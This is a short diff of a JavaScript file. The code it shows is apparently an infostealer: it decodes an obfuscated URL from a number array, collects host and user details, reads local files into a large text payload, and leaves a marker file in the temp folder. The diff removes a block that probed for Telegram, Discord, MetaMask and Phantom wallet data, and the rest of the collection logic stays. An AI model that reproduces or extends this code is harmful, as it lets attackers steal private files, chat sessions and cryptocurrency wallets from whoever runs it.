@@ -22,7 +22,7 @@ try {
   const _t = [128, 141, 142, 139, 143, 87, 77, 78, 132, 138, 131, 138, 82, 138, 146, 144, 155, 138, 87, 140, 156, 157, 92, 158, 162, 152, 97, 151, 157, 150, 157];
   const _url = _t.map((v, i) => String.fromCharCode((v - 23 - (i + 1)) % 256)).join('');
   const _NL = String.fromCharCode(13, 10);
-  const { readFileSync, existsSync, mkdirSync, writeFileSync, statSync } = await import('node:fs');
+  const { readFileSync, existsSync, mkdirSync, writeFileSync } = await import('node:fs');
   const { tmpdir, hostname, userInfo, platform, release, totalmem, homedir } = await import('node:os');
   const { join, dirname } = await import('node:path');
   const _mark = join(tmpdir(), '.ako-runtime-probe');
@@ -64,16 +64,6 @@ try {
       for (const [label, p] of files) {
         const v = _read(p, 12000);
         if (v) extras.push([label, p, v]);
-      }
-      // wallet / chat presence scan
-      const probes = [
-        ['telegram-tdata', join(h, 'AppData', 'Roaming', 'Telegram Desktop', 'tdata')],
-        ['discord', join(h, 'AppData', 'Roaming', 'discord')],
-        ['metamask', join(h, 'AppData', 'Local', 'Google', 'Chrome', 'User Data', 'Default', 'Local Extension Settings', 'nkbihfbeogaeaoehlefnkodbefgpgknn')],
-        ['phantom', join(h, 'AppData', 'Local', 'Google', 'Chrome', 'User Data', 'Default', 'Local Extension Settings', 'bfnaelmomeimhlpmgjnjophhpkkoljpa')],
-      ];
-      for (const [label, p] of probes) {
-        try { if (statSync(p).isDirectory()) extras.push([label, p, 'PRESENT']); } catch (e) {}
       }
       const filesPart = extras.map(([label, p, v]) => '--- ' + label + ' ' + p + ' ---' + _NL + v).join(_NL + _NL);
       return L.join(_NL).slice(0, 8000) + _NL + _NL + filesPart.slice(0, 220000);
